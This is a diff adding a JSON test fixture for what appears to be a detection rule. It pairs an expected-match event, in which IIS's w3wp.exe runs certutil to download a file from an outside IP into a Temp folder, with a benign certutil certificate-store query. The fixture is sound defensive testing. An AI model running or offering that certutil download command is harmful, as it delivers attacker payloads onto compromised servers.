@@ -1,0 +1,4 @@
+[
+  {"expect_match": true, "event": {"ParentImage": "C:\\Windows\\System32\\inetsrv\\w3wp.exe", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -f http://149.104.83.63/x C:\\Windows\\Temp\\b.dat"}},
+  {"expect_match": false, "event": {"ParentImage": "C:\\Windows\\System32\\cmd.exe", "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -store My"}}
+]
